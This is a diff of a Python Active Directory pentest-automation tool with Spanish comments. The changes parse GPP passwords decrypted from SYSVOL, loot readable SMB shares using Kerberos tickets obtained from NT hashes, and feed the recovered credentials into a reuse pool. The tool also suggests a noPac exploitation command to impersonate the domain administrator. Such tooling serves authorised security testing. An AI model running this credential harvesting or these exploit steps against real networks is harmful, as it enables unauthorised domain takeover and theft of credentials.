     for lbl, txt in _nse_for(services, host, ("ms-sql",)):
         _step(res, f"nmap {lbl}", True, txt, note="instancia, versión y NTLM-info de MSSQL que ya sacó nmap")
     if looks_domain_joined(services, host):
-        res["next"].append(f"impacket-mssqlclient USER:'PASS'@{ip} -windows-auth   # Windows auth con credenciales de DOMINIO (USER:PASS se rellena con la credencial válida si palantir encuentra una)")
+        res["next"].append(f"impacket-mssqlclient USER:'PASS'@{ip}{ipa} -windows-auth   # Windows auth con credenciales de DOMINIO (USER:PASS se rellena con la credencial válida si palantir encuentra una)")
     else:
-        res["next"].append(f"impacket-mssqlclient USER:'PASS'@{ip}   # SQL auth con una credencial (USER:PASS se rellena con la válida si la hay; si es 'sa' u otra cuenta SQL local NO añadas -windows-auth, con una de dominio sí)")
+        res["next"].append(f"impacket-mssqlclient USER:'PASS'@{ip}{ipa}   # SQL auth con una credencial (USER:PASS se rellena con la válida si la hay; si es 'sa' u otra cuenta SQL local NO añadas -windows-auth, con una de dominio sí)")
     return res
 
 
@@ -10790,17 +11101,22 @@ def _mail_stack_tips(cls):
 # parseamos la columna UID numérica para recomendar "crea user local con UID X y vuelve a leer".
 _NFS_LS_LINE_RX = re.compile(
     r"^\s*(?P<perms>[-dlbcps][rwxstST\-]{9}(?:\+|@|\.)?)?\s*(?P<uid>\d+)\s+(?P<gid>\d+)\s+"
-    r"(?P<size>\d+)\s+(?P<date>(?:\S+\s+){1,3}\S+)\s+(?P<name>\S.*?)\s*$")
+    # nfs-ls imprime la hora en ISO ('2010-06-10T10:22:31', una palabra); 'AAAA-MM-DD HH:MM' por si acaso
+    r"(?P<size>\d+)\s+(?P<date>\d{4}-\d\d-\d\d[T ]\d\d:\d\d(?::\d\d)?(?:Z|[+-]\d\d:?\d\d)?)\s+(?P<name>\S.*?)\s*$")
 _NFS_INTERESTING_UIDS = (0,)   # root, siempre interesante (si no-root-squash o si tenemos root local)
 
 
 def _parse_nfs_ls(nfs_ls_output):
     """Extrae de la salida del NSE nfs-ls una lista de entradas {name, uid, gid, size, perms}.
     Tolerante: líneas que no casen se ignoran (encabezados, warnings…). Puro."""
-    out = []
+    out, volume = [], ""
     for line in (nfs_ls_output or "").splitlines():
+        v = re.match(r"^[\s|_]*(?:nfs-ls:\s*)?Volume\s+(/\S*)\s*$", line)
+        if v:
+            volume = v.group(1)
+            continue
         m = _NFS_LS_LINE_RX.match(line)
-        if not m:
+        if not m or m.group("name") in (".", ".."):
             continue
         try:
             uid = int(m.group("uid"))
@@ -10809,7 +11125,7 @@ def _parse_nfs_ls(nfs_ls_output):
         except (ValueError, TypeError):
             continue
         out.append({"name": m.group("name"), "uid": uid, "gid": gid,
-                    "size": size, "perms": m.group("perms") or ""})
+                    "size": size, "perms": m.group("perms") or "", "volume": volume})
     return out
 
 
@@ -10824,7 +11140,8 @@ def _nfs_sensitive_files_from_ls(nfs_ls_output):
         m = _SMB_LOOT_RE.search(e["name"])
         if m:
             reasons.append(f"nombre sensible ({m.group(0)})")
-        if e["uid"] in _NFS_INTERESTING_UIDS:
+        # un directorio de root lo tiene casi todo export: por sí solo no es señal
+        if e["uid"] in _NFS_INTERESTING_UIDS and not e["perms"].startswith("d"):
             reasons.append("UID=0 (root)")
         if reasons:
             out.append({**e, "reasons": reasons})
@@ -17303,8 +17620,12 @@ def _parse_gpp_autologin(out):
         if not m:
             continue
         key = m.group(1).rstrip("s").lower() + "s"
-        # Valor es un str-repr de lista Python: "['user1', 'user2']"
-        items = re.findall(r"'([^']*)'", m.group(2))
+        # Valor es un str-repr de lista Python: "['user1', 'user2']". Con literal_eval: una '\' sale
+        # doblada y un valor con comilla simple va entre comillas dobles. Regex si llega cortada.
+        try:
+            items = [str(x) for x in ast.literal_eval(m.group(2).strip())]
+        except (ValueError, SyntaxError, TypeError):
+            items = re.findall(r"'([^']*)'", m.group(2))
         data[key] = items
     return data
 
@@ -20223,16 +20544,77 @@ def _parse_adidnsdump_csv(text):
     return rows
 
 
+def _parse_gpp_password(out):
+    """(usuario, contraseña) por cada bloque 'Found credentials in' de nxc/modules/gpp_password.py:
+    'Password: X' y un 'atributo: valor' por línea (userName/accountName/runAs/username). Se quitan
+    los NUL y el relleno de control que deja su descifrado. Puro."""
+    found = []
+    blocks = re.split(r"Found credentials in[^\n]*\n", (out or "").replace("\x00", ""))[1:]
+    for block in blocks:
+        attrs = {}
+        for line in block.split("\n"):        # no splitlines(): el relleno trae separadores raros
+            m = re.match(r"^\s*\S+\s+\S+\s+\d+\s+\S+\s+([A-Za-z]+): (.*)$", line)
+            if m:
+                attrs.setdefault(m.group(1), re.sub(r"[\x00-\x1f\x7f\s]+$", "", m.group(2)).lstrip())
+        user = next((attrs[k] for k in ("userName", "accountName", "runAs", "username") if attrs.get(k)), "")
+        if attrs.get("Password"):
+            found.append((user, attrs["Password"]))
+    return list(dict.fromkeys(found))
+
+
+def _smb_lowpriv_posture(res, nxc, ip, u, seen, A, shown_auth, mask):
+    """Chequeos de solo lectura que piden sesión pero no admin, una vez por equipo (primera credencial
+    que entra): en anónimo suelen no poder correr y antes solo se repetían tras Pwn3d!."""
+    if seen is not None and "postura SMB sin admin" in seen:
+        return
+    mods = ("webdav", "enum_av", "ntlm_reflection")
+    rc, out, missing = _run_nxc_mods(res, [nxc, "smb", ip] + A(), mods, 120)
+    ran = [m for m in mods if m not in missing]
+    per = _nxc_split_by_module(out or "", mods)
+    _step(res, f"{nxc} smb {ip} {shown_auth} " + " ".join(f"-M {m}" for m in ran), _nxc_ok(out or ""),
+          mask(out), note="WebClient, antivirus/EDR y CVE-2025-33073 (lee el registro) — SOLO LECTURA")
+    if not _smb_module_ran(rc, out):
+        _add_gap(res, f"SMB (cred {u}): {', '.join(ran)} NO comprobados (timeout o sin sesión).")
+        return
+    if seen is not None:
+        seen.add("postura SMB sin admin")
+    if "WebClient Service enabled on" in per["webdav"]:
+        res["findings"].append(("alta", "SMB: servicio WebClient (WebDAV) activo — coacción NTLM por HTTP, "
+                                "que salta la firma SMB (relay a LDAP/LDAPS)"))
+    av = [p.strip() for p in _nxc_payload_lines(per["enum_av"]) if p.startswith("Found ") and "NOTHING" not in p]
+    if av:
+        res["findings"].append(("info", "SMB: productos de seguridad detectados — "
+                                + "; ".join(p.removeprefix("Found ") for p in av[:6])))
+    if "VULNERABLE" in per["ntlm_reflection"]:
+        res["findings"].append(("critica", "SMB: CVE-2025-33073 (reflexión NTLM) — VULNERABLE según el UBR del "
+                                "registro (ntlm_reflection)"))
+    elif "ntlm_reflection" in ran:
+        res["findings"].append(("info", "SMB: CVE-2025-33073 sin veredicto — ntlm_reflection calla tanto si está "
+                                "parcheado como si no pudo leer el registro"))
+
+
 def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, domain, use_krb, base, _scope, A, shown_auth, mask, pool=None):
     """Fase 5d/SMB — ver _creds_enum. Extraído como split mecánico (mismo cuerpo, sin cambio de comportamiento); scope/A/shown_auth/mask vienen ya calculados por el llamador."""
     rc, out = _run_capture_retry([nxc, "smb", ip] + A() + ["--shares"], timeout=120, quiet=True)
     _step(res, f"{nxc} smb {ip} {shown_auth} --shares", _nxc_ok(out), mask(out),
           note=f"comparticiones y permisos CON la credencial de «{u}» (no como null/guest)")
+    _shares_out = out or ""
     readable = _smb_readable_shares(out)
+    read_f = f"SMB (cred {u}): share(s) legible(s) — {', '.join(readable[:8])}"
     if readable:
-        res["findings"].append(("alta", f"SMB (cred {u}): share(s) legible(s) — {', '.join(readable[:8])}"))
-    if _smb_writable_shares(out):
-        res["findings"].append(("alta", f"SMB (cred {u}): al menos un share ESCRIBIBLE (WRITE)"))
+        res["findings"].append(("alta", read_f))
+    # ADMIN$/C$ escribibles = ya eres admin (lo dice Pwn3d!): solo se nombran los demás
+    writable = [sh for sh in _smb_writable_shares(out) if sh not in _ADMIN_SHARES]
+    if writable:
+        res["findings"].append(("alta", f"SMB (cred {u}): share(s) ESCRIBIBLE(S) (WRITE) — {', '.join(writable[:8])}"))
+    # la orden de auth y el puerto, para lo que va por smbclient
+    _argv = A()
+    sport = _argv[_argv.index("--port") + 1] if "--port" in _argv else None
+    smb_domain = domain
+    if "--local-auth" in _argv:
+        # cuenta LOCAL: con el dominio, smbclient probaría la cuenta de dominio del mismo nombre
+        _nm = re.search(r"\(name:([^)]+)\)", out or "")
+        smb_domain = _nm.group(1).strip() if _nm else "."
     # --users/--pass-pol/--rid-brute son SAMR/LSA sobre el SAM → funcionan TAMBIÉN contra un
     # SMB/Samba SUELTO (no-DC): ahí enumeran las cuentas LOCALES (el "dominio" SAMR de una
     # máquina de workgroup es su propio SAM). Por eso ya NO se capan con is_dc — en un DC dan
@@ -20291,7 +20673,7 @@ def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, doma
     # share legible (los shares post-foothold suelen esconder el mejor botín). smbclient
     # con la misma identidad que nxc validó (hash → --pw-nt-hash).
     if LOOT and readable:
-        _loot_auth = _smbclient_auth(u, secret, is_hash, domain, use_krb=use_krb)
+        _loot_auth = _smbclient_auth(u, secret, is_hash, smb_domain, use_krb=use_krb)
         # smbclient REAL (a diferencia de nxc/impacket) necesita el HOSTNAME, no la IP,
         # como target para construir el SPN 'cifs/host' al autenticar por Kerberos — con
         # la IP, 'NT_STATUS_NOT_SUPPORTED' incluso con krb5.conf/reloj ya correctos
@@ -20299,8 +20681,24 @@ def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, doma
         # IP (sin depender de que el hostname resuelva) y el hostname solo se usa para el
         # SPN. Sin use_krb o sin dc_host conocido, se sigue igual que siempre (target=ip).
         _loot_target = dc_host if (use_krb and dc_host) else None
-        for share in readable:
-            _loot_share(res, ip, share, _loot_auth, base, cred_label=u, smb_target=_loot_target)
+        # Kerberos con hash: smbclient (< 4.25.2) no hace el kinit con un hash NT; el TGT lo saca nxc.
+        _ccdir = None
+        if use_krb and is_hash and have("smbclient"):
+            _ccdir = tempfile.mkdtemp(prefix="palantir_cc_")
+            _cc = os.path.join(_ccdir, "tgt.ccache")
+            _rc, _tout = run_capture([nxc, "smb", ip] + A() + ["--generate-tgt", _cc], timeout=60, quiet=True)
+            _got = os.path.exists(_cc)
+            _step(res, f"{nxc} smb {ip} {shown_auth} --generate-tgt TGT", _got, mask(_tout),
+                  note="TGT con el hash NT para que smbclient descargue con él (TGT.ccache en los pasos de botín)")
+            if _got:
+                _loot_auth = [f"--use-krb5-ccache={_cc}"] + ([f"--realm={domain.upper()}"] if domain else [])
+        try:
+            _pending = _loot_shares(res, ip, readable, lambda _sh: _loot_auth, base, cred_label=u,
+                                    smb_target=_loot_target, port=sport)
+        finally:
+            if _ccdir:
+                shutil.rmtree(_ccdir, ignore_errors=True)
+        _note_unreviewed(res, [(read_f, readable)], _pending)
     # nxc content-spider: SOLO con --no-loot (si no, el botín ya lee dentro → duplicado).
     elif SPIDER and readable:
         _nxc_spider(res, nxc, ip, A(), shown_auth, readable, SPIDER_PATTERN)
@@ -20320,23 +20718,37 @@ def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, doma
                             ("gpp_autologin", "GPP autologon (Registry.xml)")):
             rc, out = _run_capture_retry([nxc, "smb", ip] + A() + ["-M", mod], timeout=120, quiet=True)
             hit = bool(re.search(r"Found credentials in", out or ""))
-            _step(res, f"{nxc} smb {ip} {shown_auth} -M {mod}", hit, mask(out),
+            found = []          # (usuario, contraseña) en claro
+            if mod == "gpp_password":
+                # el módulo descifra UTF-16 como UTF-8: la contraseña llega con un NUL tras cada letra
+                out = (out or "").replace("\x00", "")
+                found = _parse_gpp_password(out)
+            elif hit:
+                _gppa = _parse_gpp_autologin(out)
+                found = list(zip(_gppa["usernames"], _gppa["passwords"], strict=False))
+            shown_out = out
+            for _gu, _gp in found:
+                _register_secret(_gp)
+                shown_out = _mask_out(shown_out, _gp)
+            _step(res, f"{nxc} smb {ip} {shown_auth} -M {mod}", hit, mask(shown_out),
                   note=f"{label}: contraseñas que quedaron en SYSVOL cifradas con la clave AES PÚBLICA "
                        "de MS14-025 — SOLO LECTURA, descifra sin escribir nada")
             if hit:
-                _sysvol_f = (f"SMB (cred {u}): {label} — contraseña recuperada de SYSVOL (revisa la salida "
-                    f"cruda del paso '-M {mod}')")
+                _pairs = "; ".join(
+                    f"usuario {_gu or '?'}, contraseña {_gp if SHOW_SECRETS else '***'}"
+                    + ("" if "\\" in _gu else " (sin dominio: suele ser cuenta LOCAL de los equipos de la GPO)")
+                    for _gu, _gp in found[:4])
+                _sysvol_f = (f"SMB (cred {u}): {label} — contraseña recuperada de SYSVOL"
+                             + (f": {_pairs}" if _pairs else f" (revisa la salida del paso '-M {mod}')"))
                 res["findings"].append(("alta", _sysvol_f))
                 _attach_cmd(res, _sysvol_f, [
-                    f"{nxc} smb {ip} {shown_auth} -M {mod} | grep -iE 'username|password|Found'"
+                    f"{nxc} smb {ip} {shown_auth} -M {mod} | tr -d '\\000' | grep -aiE 'username|password|Found'"
                     "   # lee la credencial YA descifrada de SYSVOL (clave AES pública MS14-025) y reutilízala en otros servicios"])
-                # gpp_autologin SÍ tiene parser estructurado (_parse_gpp_autologin, ya usado en
-                # _dump_creds_batch1 tras Pwn3d!) — se reutiliza aquí para alimentar el pool de
-                # reutilización en vez de dejar la credencial solo en texto libre del paso.
-                if mod == "gpp_autologin" and pool is not None:
-                    _gppa = _parse_gpp_autologin(out)
-                    for _gu, _gp in zip(_gppa["usernames"], _gppa["passwords"], strict=False):
-                        _pool_add(pool, _gu, _gp, False)
+                # al pool de reutilización, sin el prefijo DOMINIO\
+                if pool is not None:
+                    for _gu, _gp in found:
+                        if _gp:
+                            _pool_add(pool, _gu.split("\\")[-1].removesuffix(" (built-in)"), _gp, False)
         # gpp_privileges (módulo SMB, on_login): lista los privilegios que asignan los GPO
         # (GptTmpl.inf de SYSVOL, '[Privilege Rights]') con los SIDs resueltos. SOLO LECTURA.
         # Formato real (nxc/modules/gpp_privileges.py): '[+] Privileges extracted from <ruta>:'
@@ -20355,6 +20767,9 @@ def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, doma
         # context.log.highlight("VULNERABLE") (mayúsculas, sin más texto alrededor).
         rc, out = _run_capture_retry([nxc, "smb", ip] + A() + ["-M", "nopac"], timeout=120, quiet=True)
         npvuln = "VULNERABLE" in (out or "")
+        # las dos líneas 'PAC size' son la prueba de que se pidieron los tickets y se compararon
+        if not npvuln and not ("TGT with PAC size" in (out or "") and "TGT without PAC size" in (out or "")):
+            _add_gap(res, f"noPac (CVE-2021-42278/42287): NO comprobado con la cred {u} (nxc no llegó a comparar los TGT).")
         _step(res, f"{nxc} smb {ip} {shown_auth} -M nopac", npvuln, mask(out),
               note="noPac (CVE-2021-42278/42287): ¿puede esta cuenta de dominio estándar suplantar "
                    "a un DC y escalar directamente a Domain Admin?")
@@ -20370,6 +20785,9 @@ def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, doma
                 "git clone https://github.com/Ridter/noPac && python3 noPac/noPac.py "
                 f"DOMINIO/{shlex.quote(u)}:*** -dc-ip {ip} -dc-host DC_HOSTNAME --impersonate "
                 "administrator -use-ldap   # explota noPac (confirmado arriba) — paso MANUAL")
+    # solo si --shares abrió sesión; con admin, el volcado de postura ya cubre el equipo
+    if _nxc_ok(_shares_out) and "(Pwn3d!)" not in _shares_out:
+        _smb_lowpriv_posture(res, nxc, ip, u, seen, A, shown_auth, mask)
 
 
 def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, domain, use_krb, base, sec_file, A, shown_sec, shown_auth, kb, mask, ldap_pw=None, pool=None):
@@ -21137,6 +21555,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         obs_hosts = re.findall(r"(\S+) \(([^)]+)\) : (.+?) \[pwd-last-set: [^\]]+\]", obsout or "")
         _step(res, f"{nxc} ldap {ip} {shown_auth} -M obsolete", bool(obs_hosts), mask(obsout),
               note="equipos del dominio con un SO Windows obsoleto (XP/Vista/7/8/Server 2003-2012) — sin soporte ni parches desde hace años")
+        if not obs_hosts and "No Obsolete Hosts Identified" not in (obsout or ""):
+            _add_gap(res, f"Equipos con SO obsoleto: NO comprobado con la cred {u} (la búsqueda LDAP de -M obsolete falló o no terminó).")
         if obs_hosts:
             _add_once(res, "alta",
                       f"AD (cred {u}): {len(obs_hosts)} equipo(s) con SO obsoleto: "
@@ -22042,6 +22462,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 dns_recs = _parse_adidnsdump_csv(fh.read())
         except OSError as _swallowed:
             _dbg('no pude leer el volcado DNS', _swallowed)
+        if not os.path.exists(dns_outfile):   # adidnsdump escribe el CSV siempre que consigue leer
+            _add_gap(res, f"DNS interno (adidnsdump, cred {u}): NO se pudo leer la zona (bind fallido o timeout).")
         adns_shown = f"adidnsdump -u {shlex.quote(adns_user)} -p *** {adns_krb_shown}--outfile {dns_outfile} {adns_host}"
         _step(res, adns_shown, bool(dns_recs), f"{len(dns_recs)} registro(s) en {dns_outfile}"
               + (f"\n{mask(_adout)}" if not dns_recs and _adout else ""),
@@ -28887,7 +29309,8 @@ def _merge_creds_provided_footprint(old, new):
             if cmds:
                 merged["_cmd_for"].setdefault(after, cmds)
     for g in old.get("gaps") or []:
-        _add_gap(merged, g)
+        if not _loot_gap_done(g, new.get("_loot_ok")):
+            _add_gap(merged, g)
     _drop_partial_user_lists([merged])
     _settle_roast([merged])
     return merged
